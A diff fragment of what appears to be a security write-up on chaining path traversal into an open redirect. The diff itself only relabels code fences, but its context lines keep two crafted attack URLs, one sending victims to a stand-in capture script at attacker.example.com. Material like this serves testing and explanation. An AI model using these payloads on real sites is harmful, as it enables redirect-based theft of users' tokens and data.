@@ -218,7 +218,7 @@ credentialed request to `/verify/VALUE` including `x-csrf-token` header.
 
 Craft URL with path traversal into open redirect:
 
-```
+```text
 https://target.example.com/?code=../redirect%3furl%3dhttps://attacker.example.com/capture.php
 ```
 
@@ -252,7 +252,7 @@ request to `/check/VALUE/please` on `api.target.example.com` including
 Open redirect requires pre-registered reference. Register one pointing to
 attacker server, then craft:
 
-```
+```text
 https://target.example.com/app/..%2fredirect%3freference%3dx-x-x-x%26
 ```
 
